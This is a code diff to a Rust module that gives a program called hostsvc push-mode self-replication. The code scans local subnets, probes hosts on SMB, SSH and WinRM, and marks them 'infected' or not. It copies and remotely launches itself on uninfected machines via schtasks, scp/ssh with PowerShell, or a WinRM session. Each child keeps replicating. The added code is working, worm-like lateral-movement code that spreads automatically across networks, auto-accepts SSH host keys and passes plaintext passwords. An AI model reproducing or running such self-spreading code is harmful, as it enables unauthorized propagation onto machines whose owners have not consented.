@@ -1,10 +1,12 @@
 //! push — push-mode replication: the avalanche on one button.
 //!
-//! A node with `[push] enabled = true` scans its subnets, TCP-probes every
-//! host on its own listen port and installs itself on the uninfected ones:
-//! copy exe + config, then remote-launch (schtasks on Windows, ssh on Unix).
-//! Every installed child keeps `push.enabled = true`, so it becomes a
-//! replication centre itself — the avalanche rolls on its own.
+//! A node with `[push] enabled = true` scans its subnets and TCP-probes every
+//! host's *doors*: the listen port (a hostsvc instance already runs there),
+//! SMB 445, SSH 22 and WinRM 5985. All closed → ghost: skipped silently.
+//! Open doors → install through the first working channel, priority
+//! SMB → SSH → WinRM on Windows, SSH on Unix. Every installed child keeps
+//! `push.enabled = true`, so it becomes a replication centre itself —
+//! the avalanche rolls on its own.
 //!
 //! Everything is best-effort, like [`crate::ble`] and [`crate::usb`]: failed
 //! hosts go on a retry cooldown, the other channels (TCP, UDP, seeds) keep
@@ -70,7 +72,7 @@ fn push_cycle(
     // sequentially; batches run at the same time.
     let timeout = Duration::from_millis(cfg.push.probe_timeout_ms.max(1));
     let port = cfg.network.listen_port;
-    let mut uninfected = Vec::new();
+    let mut probed = Vec::new();
     thread::scope(|scope| {
         let mut handles = Vec::new();
         for batch in candidates.chunks(PROBE_FANOUT) {
@@ -78,23 +80,36 @@ fn push_cycle(
             handles.push(scope.spawn(move || {
                 owned
                     .into_iter()
-                    // probe == true  → port open  → hostsvc already runs there
-                    // probe == false → refused/timeout → uninfected candidate
-                    .filter(|ip| !probe(*ip, port, timeout))
-                    .collect::<Vec<IpAddr>>()
+                    // infected → hostsvc already runs there: not a candidate.
+                    .filter_map(|ip| {
+                        let doors = doors_of(ip, port, timeout);
+                        (!doors.infected).then_some((ip, doors))
+                    })
+                    .collect::<Vec<(IpAddr, Doors)>>()
             }));
         }
         for handle in handles {
             if let Ok(list) = handle.join() {
-                uninfected.extend(list);
+                probed.extend(list);
             }
         }
     });
 
     let mut installed = 0;
-    for ip in uninfected.into_iter().take(cfg.push.max_per_cycle.max(1)) {
+    for (ip, doors) in probed {
+        if !doors.any_channel() {
+            // Ghost: every door closed — powered off, asleep or firewalled.
+            // Skip silently and retry once the cooldown expires.
+            cooldowns.insert(ip, Instant::now());
+            continue;
+        }
+        if installed >= cfg.push.max_per_cycle.max(1) {
+            // max_per_cycle bounds the work after a long sleep; the rest
+            // waits for the next cycle.
+            break;
+        }
         let name = child_name(&ip);
-        match install_child(cfg, exe, ip, self_ip) {
+        match install_child(cfg, exe, ip, doors, self_ip) {
             Ok(()) => {
                 cooldowns.remove(&ip);
                 installed += 1;
@@ -189,10 +204,56 @@ fn subnet_hosts(network: u32, prefix: u32) -> Vec<IpAddr> {
     (net + 1..bcast).map(|v| IpAddr::V4(Ipv4Addr::from(v))).collect()
 }
 
-/// TCP-probe one host on our listen port. Open = a hostsvc instance already
-/// runs there (including grandchildren we never saw in the peer table).
+/// TCP-probe one host on one port. Open = something listens there.
 fn probe(host: IpAddr, port: u16, timeout: Duration) -> bool {
     TcpStream::connect_timeout(&SocketAddr::new(host, port), timeout).is_ok()
+}
+
+/// Which doors a remote host opens. `infected` means our listen port is open,
+/// so a hostsvc instance already runs there. The others are candidate install
+/// channels, in priority order: SMB, SSH, WinRM.
+#[derive(Debug, Clone, Copy, Default)]
+struct Doors {
+    infected: bool,
+    smb: bool,
+    ssh: bool,
+    winrm: bool,
+}
+
+impl Doors {
+    /// Is at least one install channel open? All-false + not-infected = ghost.
+    fn any_channel(&self) -> bool {
+        self.smb || self.ssh || self.winrm
+    }
+}
+
+#[cfg(windows)]
+fn doors_of(host: IpAddr, listen_port: u16, timeout: Duration) -> Doors {
+    Doors {
+        infected: probe(host, listen_port, timeout),
+        smb: probe(host, 445, timeout),
+        ssh: probe(host, 22, timeout),
+        winrm: probe(host, 5985, timeout),
+    }
+}
+
+#[cfg(not(windows))]
+fn doors_of(host: IpAddr, _listen_port: u16, timeout: Duration) -> Doors {
+    // Unix: SSH is the only remote-install channel we have.
+    Doors {
+        ssh: probe(host, 22, timeout),
+        ..Default::default()
+    }
+}
+
+/// SSH target: `user@host` when `[push] user` is set, plain IP otherwise.
+#[cfg(windows)]
+fn ssh_target(cfg: &Config, ip: &IpAddr) -> String {
+    if cfg.push.user.is_empty() {
+        ip.to_string()
+    } else {
+        format!("{}@{}", cfg.push.user, ip)
+    }
 }
 
 // ---- Child installation
@@ -248,13 +309,14 @@ fn temp_config_file(child: &Config) -> Result<PathBuf, String> {
     Ok(path)
 }
 
-/// Copy + launch one child. Platform-specific transport, one result type.
-fn install_child(cfg: &Config, exe: &Path, ip: IpAddr, self_ip: Option<Ipv4Addr>) -> Result<(), String> {
+/// Copy + launch one child through the best open door. Platform-specific
+/// transport, one result type.
+fn install_child(cfg: &Config, exe: &Path, ip: IpAddr, doors: Doors, self_ip: Option<Ipv4Addr>) -> Result<(), String> {
     let child = child_config(cfg, self_ip, &ip);
     let remote = remote_dir(cfg);
     let tmp = temp_config_file(&child)?;
     #[cfg(windows)]
-    let result = install_child_windows(cfg, exe, &ip, &remote, &tmp);
+    let result = install_child_windows(cfg, exe, &ip, doors, &remote, &tmp);
     #[cfg(not(windows))]
     let result = install_child_unix(cfg, exe, &ip, &remote, &tmp);
     let _ = std::fs::remove_file(&tmp);
@@ -262,7 +324,34 @@ fn install_child(cfg: &Config, exe: &Path, ip: IpAddr, self_ip: Option<Ipv4Addr>
 }
 
 #[cfg(windows)]
-fn install_child_windows(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, tmp: &Path) -> Result<(), String> {
+fn install_child_windows(cfg: &Config, exe: &Path, ip: &IpAddr, doors: Doors, remote: &Path, tmp: &Path) -> Result<(), String> {
+    // Try every open door in priority order. Failures are joined so the
+    // operator can see which channel failed and why.
+    let mut errors: Vec<String> = Vec::new();
+    if doors.smb {
+        match install_via_smb(cfg, exe, ip, remote, tmp) {
+            Ok(()) => return Ok(()),
+            Err(e) => errors.push(format!("smb: {e}")),
+        }
+    }
+    if doors.ssh {
+        match install_via_ssh(cfg, exe, ip, remote, tmp) {
+            Ok(()) => return Ok(()),
+            Err(e) => errors.push(format!("ssh: {e}")),
+        }
+    }
+    if doors.winrm {
+        match install_via_winrm(cfg, exe, ip, remote, tmp) {
+            Ok(()) => return Ok(()),
+            Err(e) => errors.push(format!("winrm: {e}")),
+        }
+    }
+    Err(errors.join("; "))
+}
+
+/// Door 1 — SMB: UNC copy into `C$`/`D$`, then launch via Task Scheduler.
+#[cfg(windows)]
+fn install_via_smb(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, tmp: &Path) -> Result<(), String> {
     let host = ip.to_string();
     let dir = unc_path(ip, remote);
     // mkdir first (copy refuses missing dirs); "already exists" is fine.
@@ -289,6 +378,72 @@ fn install_child_windows(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, t
     }
     run(&mut create)?;
     run(Command::new("schtasks").args(["/Run", "/S", &host, "/TN", &task_name]))
+}
+
+/// Door 2 — SSH: scp exe + config, then Start-Process over ssh. All remote
+/// commands use single quotes only: cmd.exe on the far side does not strip
+/// them, and the paths contain no spaces, so no quoting is needed there.
+#[cfg(windows)]
+fn install_via_ssh(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, tmp: &Path) -> Result<(), String> {
+    let host = ssh_target(cfg, ip);
+    let dir = remote.to_string_lossy().replace('/', "\\");
+    let opts = ["-o", "BatchMode=yes", "-o", "StrictHostKeyChecking=accept-new"];
+
+    let mut mkdir = Command::new("ssh");
+    mkdir.args(opts);
+    mkdir.args([host.clone(), format!("powershell -NoProfile -Command if (-not (Test-Path '{dir}')) {{ New-Item -ItemType Directory -Force -Path '{dir}' | Out-Null }}")]);
+    run(&mut mkdir)?;
+
+    let mut scp_exe = Command::new("scp");
+    scp_exe.args(opts);
+    scp_exe.args([exe.to_string_lossy().to_string(), format!("{host}:{dir}/hostsvc.exe")]);
+    run(&mut scp_exe)?;
+
+    let mut scp_cfg = Command::new("scp");
+    scp_cfg.args(opts);
+    scp_cfg.args([tmp.to_string_lossy().to_string(), format!("{host}:{dir}/config.toml")]);
+    run(&mut scp_cfg)?;
+
+    // Start-Process detaches the child, so ssh does not block on it.
+    let mut launch = Command::new("ssh");
+    launch.args(opts);
+    launch.args([host, format!("powershell -NoProfile -Command Start-Process -FilePath '{dir}\\hostsvc.exe' -ArgumentList '--config','{dir}\\config.toml'")]);
+    run(&mut launch)
+}
+
+/// Door 3 — WinRM: one PowerShell script does mkdir, both copies and the
+/// launch inside a PSSession. The whole script lives in single quotes so the
+/// outer Command arg (double-quoted by std) never needs nested escaping.
+#[cfg(windows)]
+fn install_via_winrm(cfg: &Config, exe: &Path, ip: &IpAddr, remote: &Path, tmp: &Path) -> Result<(), String> {
+    let dir = remote.to_string_lossy().replace('/', "\\");
+    let creds = if cfg.push.user.is_empty() {
+        String::new()
+    } else {
+        let pass = cfg.push.password.replace('\'', "''");
+        format!(
+            " -Credential (New-Object System.Management.Automation.PSCredential('{}', (ConvertTo-SecureString '{pass}' -AsPlainText -Force)))",
+            cfg.push.user
+        )
+    };
+    let script = format!(
+        "$ErrorActionPreference='Stop'; \
+         $s = New-PSSession -ComputerName '{ip}'{creds}; \
+         Invoke-Command -Session $s -ScriptBlock {{ New-Item -ItemType Directory -Force -Path '{dir}' | Out-Null }}; \
+         Copy-Item -LiteralPath '{}' -Destination '{}\\hostsvc.exe' -ToSession $s -Force; \
+         Copy-Item -LiteralPath '{}' -Destination '{}\\config.toml' -ToSession $s -Force; \
+         Invoke-Command -Session $s -ScriptBlock {{ Start-Process -FilePath '{}\\hostsvc.exe' -ArgumentList '--config','{}\\config.toml' }}; \
+         Remove-PSSession $s",
+        exe.to_string_lossy(),
+        dir,
+        tmp.to_string_lossy(),
+        dir,
+        dir,
+        dir,
+    );
+    let mut ps = Command::new("powershell");
+    ps.args(["-NoProfile", "-NonInteractive", "-Command", &script]);
+    run(&mut ps)
 }
 
 #[cfg(not(windows))]
